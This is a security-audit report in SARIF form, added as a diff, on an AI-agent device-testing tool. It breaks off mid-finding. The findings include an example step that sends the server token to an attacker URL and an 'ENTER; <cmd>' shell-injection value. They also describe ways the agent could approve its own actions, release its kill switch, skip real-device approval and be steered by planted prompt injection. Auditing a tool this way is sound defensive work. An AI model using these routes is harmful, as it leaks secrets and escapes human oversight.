@@ -1,0 +1,2124 @@
+{
+  "$schema": "https://json.schemastore.org/sarif-2.1.0.json",
+  "version": "2.1.0",
+  "runs": [
+    {
+      "tool": {
+        "driver": {
+          "name": "security-audit-unit-review",
+          "rules": [
+            {
+              "id": "missing-authentication",
+              "name": "missing-authentication",
+              "shortDescription": {
+                "text": "missing-authentication"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-306"
+                ]
+              }
+            },
+            {
+              "id": "command-injection",
+              "name": "command-injection",
+              "shortDescription": {
+                "text": "command-injection"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-78"
+                ]
+              }
+            },
+            {
+              "id": "arbitrary-file-read",
+              "name": "arbitrary-file-read",
+              "shortDescription": {
+                "text": "arbitrary-file-read"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-73"
+                ]
+              }
+            },
+            {
+              "id": "authorization-bypass",
+              "name": "authorization-bypass",
+              "shortDescription": {
+                "text": "authorization-bypass"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-863"
+                ]
+              }
+            },
+            {
+              "id": "privilege-escalation",
+              "name": "privilege-escalation",
+              "shortDescription": {
+                "text": "privilege-escalation"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-269"
+                ]
+              }
+            },
+            {
+              "id": "secret-exposure",
+              "name": "secret-exposure",
+              "shortDescription": {
+                "text": "secret-exposure"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-200"
+                ]
+              }
+            },
+            {
+              "id": "exposed-debug-interface",
+              "name": "exposed-debug-interface",
+              "shortDescription": {
+                "text": "exposed-debug-interface"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-306"
+                ]
+              }
+            },
+            {
+              "id": "path-traversal",
+              "name": "path-traversal",
+              "shortDescription": {
+                "text": "path-traversal"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-22"
+                ]
+              }
+            },
+            {
+              "id": "dlp-bypass",
+              "name": "dlp-bypass",
+              "shortDescription": {
+                "text": "dlp-bypass"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-693"
+                ]
+              }
+            },
+            {
+              "id": "supply-chain",
+              "name": "supply-chain",
+              "shortDescription": {
+                "text": "supply-chain"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-494"
+                ]
+              }
+            },
+            {
+              "id": "confused-deputy",
+              "name": "confused-deputy",
+              "shortDescription": {
+                "text": "confused-deputy"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-441"
+                ]
+              }
+            },
+            {
+              "id": "prompt-injection",
+              "name": "prompt-injection",
+              "shortDescription": {
+                "text": "prompt-injection"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-1427"
+                ]
+              }
+            },
+            {
+              "id": "approval-bypass",
+              "name": "approval-bypass",
+              "shortDescription": {
+                "text": "approval-bypass"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-863"
+                ]
+              }
+            },
+            {
+              "id": "resource-exhaustion",
+              "name": "resource-exhaustion",
+              "shortDescription": {
+                "text": "resource-exhaustion"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-400"
+                ]
+              }
+            },
+            {
+              "id": "race-condition",
+              "name": "race-condition",
+              "shortDescription": {
+                "text": "race-condition"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-362"
+                ]
+              }
+            },
+            {
+              "id": "insufficient-signature-verification",
+              "name": "insufficient-signature-verification",
+              "shortDescription": {
+                "text": "insufficient-signature-verification"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-494"
+                ]
+              }
+            },
+            {
+              "id": "sandbox-disabled",
+              "name": "sandbox-disabled",
+              "shortDescription": {
+                "text": "sandbox-disabled"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-250"
+                ]
+              }
+            },
+            {
+              "id": "improper-certificate-validation",
+              "name": "improper-certificate-validation",
+              "shortDescription": {
+                "text": "improper-certificate-validation"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-295"
+                ]
+              }
+            },
+            {
+              "id": "insufficient-verification-of-data-authenticity",
+              "name": "insufficient-verification-of-data-authenticity",
+              "shortDescription": {
+                "text": "insufficient-verification-of-data-authenticity"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-345"
+                ]
+              }
+            },
+            {
+              "id": "untrusted-search-path",
+              "name": "untrusted-search-path",
+              "shortDescription": {
+                "text": "untrusted-search-path"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-427"
+                ]
+              }
+            },
+            {
+              "id": "stored-xss",
+              "name": "stored-xss",
+              "shortDescription": {
+                "text": "stored-xss"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-79"
+                ]
+              }
+            },
+            {
+              "id": "argument-injection",
+              "name": "argument-injection",
+              "shortDescription": {
+                "text": "argument-injection"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-88"
+                ]
+              }
+            },
+            {
+              "id": "privilege-boundary",
+              "name": "privilege-boundary",
+              "shortDescription": {
+                "text": "privilege-boundary"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-668"
+                ]
+              }
+            },
+            {
+              "id": "path-confinement-bypass",
+              "name": "path-confinement-bypass",
+              "shortDescription": {
+                "text": "path-confinement-bypass"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-22"
+                ]
+              }
+            },
+            {
+              "id": "xss",
+              "name": "xss",
+              "shortDescription": {
+                "text": "xss"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-79"
+                ]
+              }
+            },
+            {
+              "id": "local-file-read",
+              "name": "local-file-read",
+              "shortDescription": {
+                "text": "local-file-read"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-73"
+                ]
+              }
+            },
+            {
+              "id": "secret-in-process-args",
+              "name": "secret-in-process-args",
+              "shortDescription": {
+                "text": "secret-in-process-args"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-214"
+                ]
+              }
+            },
+            {
+              "id": "sensitive-data-exposure",
+              "name": "sensitive-data-exposure",
+              "shortDescription": {
+                "text": "sensitive-data-exposure"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-200"
+                ]
+              }
+            },
+            {
+              "id": "insecure-permissions",
+              "name": "insecure-permissions",
+              "shortDescription": {
+                "text": "insecure-permissions"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-276"
+                ]
+              }
+            },
+            {
+              "id": "integrity-check-bypass",
+              "name": "integrity-check-bypass",
+              "shortDescription": {
+                "text": "integrity-check-bypass"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-354"
+                ]
+              }
+            },
+            {
+              "id": "improper-restriction-of-authentication-attempts",
+              "name": "improper-restriction-of-authentication-attempts",
+              "shortDescription": {
+                "text": "improper-restriction-of-authentication-attempts"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-307"
+                ]
+              }
+            },
+            {
+              "id": "download-without-integrity-check",
+              "name": "download-without-integrity-check",
+              "shortDescription": {
+                "text": "download-without-integrity-check"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-494"
+                ]
+              }
+            },
+            {
+              "id": "insecure-temp-file",
+              "name": "insecure-temp-file",
+              "shortDescription": {
+                "text": "insecure-temp-file"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-377"
+                ]
+              }
+            },
+            {
+              "id": "local-impersonation",
+              "name": "local-impersonation",
+              "shortDescription": {
+                "text": "local-impersonation"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-350"
+                ]
+              }
+            },
+            {
+              "id": "authorization",
+              "name": "authorization",
+              "shortDescription": {
+                "text": "authorization"
+              },
+              "properties": {
+                "tags": [
+                  "security",
+                  "external/cwe/cwe-863"
+                ]
+              }
+            }
+          ]
+        }
+      },
+      "results": [
+        {
+          "ruleId": "missing-authentication",
+          "level": "error",
+          "message": {
+            "text": "Dashboard local mode trusts every loopback client, including apps inside AVD emulators (10.0.2.2) and iOS simulators. Code under test can drive every device, including real phones, install APKs, read captured API traffic of all devices (tokens and personal test data), approve the agent's pending risky actions and release the kill switch. This breaks the threat model's 'app under test' and 'kill switch only a person can release' defences. Missing control: Local mode has no per-session secret or token. The defence rests on headers that only a browser fills in honestly, but less-trusted code under test on the same host (emulators, simulators) can reach the loopback listener. Fix: In local mode, require a random per-launch secret (set as a SameSite=Strict cookie when the dashboard is opened via a URL that carries the secret, or a header) on every route. Refuse requests whose peer address is not the local user's own loopback, and do not treat Origin as proof of a person for unfreeze/approvals."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 30
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "4fc3231f058149bd3114d7e80df755c5"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "command-injection",
+          "level": "error",
+          "message": {
+            "text": "Unknown key names go unquoted into the device shell in Device.key (press_key gets around the device_shell policy and approval). The agent runs any shell command on the emulator without the approval and policy that the `shell` tool needs. On rooted images that can include reading app data or captured tokens, and reaching internal networks from the device. Missing control: Nothing checks that the key is a known name or an integer before it goes into the shell string. A value like `ENTER; <cmd>` runs <cmd> as a device shell command. press_key is not in the device_shell group (policy.py:48), so neither the locked profile's deny nor the Claude Code approval prompt applies to it (claude_code.py:52-54 pre-approves it). Fix: Accept only KEYCODES names or a value that int() accepts, raise an error for anything else, and send str(int(code)) to the shell."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/device.py"
+                },
+                "region": {
+                  "startLine": 196
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "d5970651d8aa427617cf7560ea0b42d5"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "command-injection",
+          "level": "error",
+          "message": {
+            "text": "logcat level goes unquoted into the device shell in Device.logs (app_logs is read-only/observe). Any device shell command can run through a tool that is classed as read-only. This gets around the locked profile's device_shell deny and the Claude Code approval for shell, and it gives observe-scoped callers a device shell that otherwise needs admin. Missing control: `level` is not checked against V/D/I/W/E/F/S and is not quoted. `lines` is cast to int on the same line. app_logs is in READ_ONLY (policy.py:51), so it needs only 'observe' scope (policy.py:214), is not in device_shell, and is pre-approved. Fix: Check that level matches [VDIWEFS] (for example, raise ValueError when `level.upper() not in 'VDIWEFS'` or its length is not 1) before the command is built."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/device.py"
+                },
+                "region": {
+                  "startLine": 374
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "6e080af4b16f1ec51ab4a1e34f89fa0d"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "command-injection",
+          "level": "error",
+          "message": {
+            "text": "Package name goes unquoted into `pm path` in devloop.smart_install and app_update. Any device shell command runs on every selected emulator without the device_shell policy or approval. Missing control: The package name is not quoted and is not checked against Android's package-name format. install_apk is a pre-approved 'control' tool and is not in the host or device_shell groups. Fix: Use shlex.quote(package) at lines 278 and 315, and require re.fullmatch(r\"[A-Za-z][\\w]*(\\.[A-Za-z][\\w]*)+\", package) in smart_install and detect()."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/devloop.py"
+                },
+                "region": {
+                  "startLine": 278
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "0d58b7924d69bbc1f652885bcc95d696"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "arbitrary-file-read",
+          "level": "error",
+          "message": {
+            "text": "Ticket steps given as a file path read any host file, so a control token can read the admin server token. The caller can read any host file that parses as a YAML string or list. This includes ~/.infinitebuild/server_token, the legacy token that tokens.check (tokens.py:101-102) treats as admin, so control escalates to admin. It also includes files such as ~/.git-credentials and private keys. The same path gets past a policy `projects:` restriction for MCP agents. Missing control: Nothing limits the step-file path to the project's tests folder or to INFINITEBUILD_PROJECTS. policy.denied only path-checks the keys project/project_dir/path/tests/folder (policy.py:370), never `steps`. Fix: Accept only inline steps from REST/MCP callers. If a path must be accepted, resolve it and require it to be inside the ticket's project tests folder, then reject a result that is not a list of steps."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/loop.py"
+                },
+                "region": {
+                  "startLine": 271
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "55922fee671b7b119fcc54dcfe7da65f"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "authorization-bypass",
+          "level": "error",
+          "message": {
+            "text": "Ticket look/check run `shell` steps for control-scope callers and under the locked profile, getting past the device_shell scope and policy. A control token or a locked-profile agent runs arbitrary shell commands on Android devices. On iOS simulators the same step runs `sh -c` on the macOS host (see the next finding), which gives host command execution as the user. Missing control: No step-level check applies the device_shell group (admin scope, denied in `locked`) to `shell` steps in caller-supplied ticket steps. tokens.py:9 says device shell is admin-only. Fix: In look/check/shrink, reject `shell` steps (including those nested in `repeat`) unless policy.denied('shell', ...) passes for the current caller scope and policy."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/loop.py"
+                },
+                "region": {
+                  "startLine": 341
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "947fbba0ada6c2cfb10fc259cc9b6923"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "privilege-escalation",
+          "level": "error",
+          "message": {
+            "text": "remote_control_link hands a control-scope caller a full-dashboard credential that includes admin powers, approvals and unfreeze. A control-scope token holder gets admin-level actions (installs, update/rollback with process restart, device shell through the dashboard), unredacted captured traffic, and the power to approve its own pending approvals and lift the kill switch, which the threat model says only a person can do. Missing control: Nothing requires the admin scope or a human approval before the tool mints a credential that is stronger than admin. The tool is also not in the outbound group, so the outbound budget and require_approval: [outbound] do not apply. Its weaker sibling share_link (view-only) is outbound and therefore needs admin. Fix: Have tool_scope return 'admin' for remote_control_link (or add it to the outbound group for public=True and require admin for any form), and have create_control refuse when policy.CALLER_SCOPE or the HTTP token scope is below admin."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mcp_server.py"
+                },
+                "region": {
+                  "startLine": 887
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "e50672c1b9e9a36eaa9ec95a84135f7d"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "secret-exposure",
+          "level": "error",
+          "message": {
+            "text": "Control-scope REST steps expand ${env.*}, exposing the server token and other process secrets. A step like {goto: \"https://attacker/?t=${env.INFINITEBUILD_SERVER_TOKEN}\"} on a web device sends the legacy admin token, the webhook secret or cloud keys to the attacker. That turns a control token into admin, and the DLP check only ever sees the placeholder. Missing control: Steps from a REST caller or an agent reach a resolver made for the operator's own test files. That resolver expands any process environment variable, and nothing restricts this to an allow-list. mask() (accounts.py:168) hides only account values, so env values also appear unmasked in error text. Fix: Do not expand ${env.*} in steps that come from REST, MCP or tickets (or allow only names listed in an explicit allow-list), and pass untrusted steps through a resolver that handles ${account.*} only."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/server.py"
+                },
+                "region": {
+                  "startLine": 423
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "a8c02fb4a4479e048bc2d5080242bbca"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "high",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "privilege-escalation",
+          "level": "error",
+          "message": {
+            "text": "Shipped server compose puts the autopilot agent and its builds next to the host Docker socket and host network, so the agent can read the scrubbed server secret. Root on the Docker host, the server's admin API token and webhook secret (so it can forge webhooks and drive the fleet), and access to host-loopback and internal-network services through the host network. This breaks the threat-model row 'The autopilot agent itself | Reads the server's secrets from its environment'. Missing control: The deployment gives every process in the server container, including the autopilot agent and project builds, the Docker socket and the host network namespace. Nothing isolates the agent from the daemon socket, so the 'secrets removed from its environment' defence can be undone by reading the container's configuration from the daemon. Fix: Do not run the autopilot agent or project builds in the container that holds docker.sock. Run them in a separate container or as a separate user with no socket, no host network and no server env, or put a Docker socket proxy in front of the daemon that allows only the container operations the redroid backend uses (create/start/stop/rm/pause/commit for infinitebuild-* names) and denies inspect of the server container and privileged runs that bind-mount the host."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "deploy/docker-compose.yml"
+                },
+                "region": {
+                  "startLine": 14
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "2b0dd47f3fd194547f461763baed5d48"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "medium",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "secret-exposure",
+          "level": "error",
+          "message": {
+            "text": "Test-step expansion `${env.NAME}` exposes any environment variable of the InfiniteBuild process to agents and token holders. An agent or a control-scope token reads every secret in the environment of the MCP or server process. Examples are cloud keys, GitHub tokens, API keys, and INFINITEBUILD_* settings. A `goto` on a web device sends them off the machine outside the outbound group and DLP. This defeats the threat-model defences that keep secrets out of the agent's reach and that claim Claude never sees secret values. Missing control: resolve() has no allow-list of the env names a test may read, and the expanded env values are never added to the set that mask()/DLP redact. do_steps is in no policy group, so it is allowed with a 'control' token and in the 'safe' and 'locked' profiles. Fix: Expand `${env.NAME}` only for names in an operator-set allow-list, or only for names with a fixed prefix such as INFINITEBUILD_TEST_*. Add every expanded value to secrets() so that mask() and dlp.scan redact it."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/accounts.py"
+                },
+                "region": {
+                  "startLine": 152
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "aac74e13db4977c3e8d0c6b37ce2cae5"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "medium",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "command-injection",
+          "level": "error",
+          "message": {
+            "text": "Package name goes unquoted into the device shell in explorer.monkey (bug_hunt). Any device shell command can run without the device_shell policy or the approval prompt. Missing control: `package` is not passed through shlex.quote, and seed, throttle_ms and events are not cast to int. The sibling Device.launch (device.py:285) quotes the same value. bug_hunt is a pre-approved 'control' tool and is not in device_shell. Fix: Use shlex.quote(package) and int() on seed, throttle_ms and events, as Device.launch does."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/explorer.py"
+                },
+                "region": {
+                  "startLine": 188
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "5ab8db87601590fb5efaad642fcecc72"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "medium",
+            "security-severity": "8.0",
+            "second_check": "refuted"
+          }
+        },
+        {
+          "ruleId": "privilege-escalation",
+          "level": "error",
+          "message": {
+            "text": "Control-scope token can start the autopilot agent with its own ticket text. A control token becomes an unattended agent on the host, running whatever the token holder writes as the ticket. The fence is only text in the prompt, and the token holder writes both the ticket and the request. Missing control: Starting autopilot is not checked against the admin scope, though it leads to host builds, commits and outbound PRs, all of which are admin-only actions. Fix: Require admin scope when body.autopilot is set (or never start autopilot from REST), for example by having route_scope or tickets() check the body."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/server.py"
+                },
+                "region": {
+                  "startLine": 395
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "9b0fedd95f1becf3cfa00a8327c49b98"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "medium",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "exposed-debug-interface",
+          "level": "error",
+          "message": {
+            "text": "Headless Chromium opens an unauthenticated DevTools (CDP) port on fixed 127.0.0.1:9222 that emulated/simulated apps under test can reach. The attacker can read cookies and storage of every web device (test-account sessions), navigate pages to file:// and read host files with Runtime.evaluate, and use Browser.setDownloadBehavior to write files anywhere the user can write, which leads to code execution on the developer machine. Policy, audit and rate limits are all bypassed. Missing control: Nothing authenticates the CDP endpoint and it is opened by default; the code's own screencast uses context.new_cdp_session (stream.py:184), so the TCP port is not needed for streaming. Fix: Do not pass --remote-debugging-port by default and let Playwright use its pipe transport. If a DevTools endpoint is needed for devtools_info, make it opt-in, put it on a random port, and say clearly that any local process or emulator can drive it."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/web.py"
+                },
+                "region": {
+                  "startLine": 282
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "dc06564b8a429b54454fa1ba057e28b1"
+          },
+          "properties": {
+            "severity": "high",
+            "confidence": "medium",
+            "security-severity": "8.0",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "command-injection",
+          "level": "warning",
+          "message": {
+            "text": "Shell injection into the device shell through the 'url' action. Arbitrary device-shell commands on any emulator or real phone. The dashboard offers no shell otherwise, and the policy treats device shell as a separate group. On redroid, the shell is in a --privileged container (backends.py:102), so root there reaches the host. Missing control: The URL is not quoted with shlex.quote before it goes into the shell string, and its form is not validated. Fix: Use shlex.quote(a['url']) (or pass am arguments without a shell), and accept only URL schemes that parse."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 478
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "4b3c4ab7228f0344fbe6403f0c19069e"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "path-traversal",
+          "level": "warning",
+          "message": {
+            "text": "Recorded-test name allows writing .yaml files anywhere (path traversal). Creates or overwrites any file ending in .yaml that the host user can write, outside InfiniteBuild's folders, with partly attacker-chosen content. Examples are project config or CI files, or other tests. Missing control: There is no check that the name is a plain file name, or that the resolved path stays under ./tests. Fix: Require name to match [A-Za-z0-9._-]{1,80} (no leading dot), or check that the resolved path is inside the resolved tests folder."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dashboard.py"
+                },
+                "region": {
+                  "startLine": 502
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "a7afb5808acc54892b576af440c5d793"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "dlp-bypass",
+          "level": "warning",
+          "message": {
+            "text": "Data-loss check passes everything after the first 2,000,000 characters. Secrets and test-account values leave the computer without triggering the data-loss check or the canary tripwire that the threat model relies on. Missing control: Content beyond the inspection limit is passed, not blocked. Padding the arguments with 2 MB of filler hides any secret or canary after it, and redact_file (dlp.py:150) also leaves secrets past 2 MB. Fix: In check_outbound, block (return a refusal) when the serialized arguments are longer than MAX_SCAN. In redact/redact_file, scan the whole text in chunks instead of truncating."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/dlp.py"
+                },
+                "region": {
+                  "startLine": 109
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "5f477d67c5d1f33f837cd9ba96266669"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "primitive"
+          }
+        },
+        {
+          "ruleId": "supply-chain",
+          "level": "warning",
+          "message": {
+            "text": "build-image clones third-party redroid-script at an unpinned HEAD and runs it (and its requirements) without integrity checks. A change upstream runs with the user's permissions on the developer machine the next time build-image runs. Missing control: No commit SHA pin or hash check before code from a third-party repository is installed and run on the host. The project pins and verifies its own releases and Actions but does not pin this. Fix: Check out a fixed, reviewed commit SHA (git fetch <sha> && git checkout <sha>) and install its requirements with --require-hashes, or vendor the script."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/images.py"
+                },
+                "region": {
+                  "startLine": 177
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "a74c57e243e13a106981aa410c39dee8"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "confused-deputy",
+          "level": "warning",
+          "message": {
+            "text": "Ticket `source` makes the server's GitHub CLI read any issue its credentials can reach. The caller can read titles, bodies and labels of private issues in any repository that the server's GitHub account can access. Missing control: The repository is not limited to the project's own repo or to an allow-list. Only the `project` field is checked (server.py:386). Fix: Accept only issues of the configured project's repository (or an allow-list), or ignore `source` for REST callers below admin."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/loop.py"
+                },
+                "region": {
+                  "startLine": 214
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "24ddd403a53629e07f832fdb74764fd7"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "prompt-injection",
+          "level": "warning",
+          "message": {
+            "text": "Tools that return app, crash or diagnosis text are not labelled as untrusted data, unlike their siblings. Instructions planted in the app under test reach the agent through test/verify/chaos_test/run_test answers without the defence that the threat model promises, which makes it easier to steer the agent. Missing control: The 'treat as data' label is applied by a fixed name list. Tools added later that return the same untrusted content (sibling diagnose/crashes are labelled) were never brought under it. Fix: Add test, verify, chaos_test, run_test, run_tests, accessibility_check (and other tools that echo app or ticket text) to UNTRUSTED_OUTPUT, or label by default and opt out tools that are known clean."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/mcp_server.py"
+                },
+                "region": {
+                  "startLine": 47
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "9c21046bd782a3c4f7a5816db763448a"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "approval-bypass",
+          "level": "warning",
+          "message": {
+            "text": "Required human approval for real devices is skipped when the phone is named by serial, label, 'physical' or 'usb'. With `require_approval: [real_devices]` set, the agent drives, installs to, or reads the screen of a real phone that someone is testing by hand, and no person approves it. Missing control: The approval decision for the real_devices group is made on a text heuristic of the arguments rather than on the resolved device set, and it ignores the serial, label, 'physical' and 'usb' selectors that fleet.devices accepts. Fix: Decide about real devices after resolving the selector: have fleet.devices (or guard) call realdev.real_serials on the chosen devices and require approval when any of them is real, and remove the early return at policy.py:266-268."
+          },
+          "locations": [
+            {
+              "physicalLocation": {
+                "artifactLocation": {
+                  "uri": "infinitebuild/policy.py"
+                },
+                "region": {
+                  "startLine": 270
+                }
+              }
+            }
+          ],
+          "partialFingerprints": {
+            "primaryLocationLineHash": "57a9ccbbd127ae143e0acc293a42df9b"
+          },
+          "properties": {
+            "severity": "medium",
+            "confidence": "high",
+            "security-severity": "5.5",
+            "second_check": "confirmed"
+          }
+        },
+        {
+          "ruleId": "resource-exhaustion",
+          "level": "warning",
+          "message": {
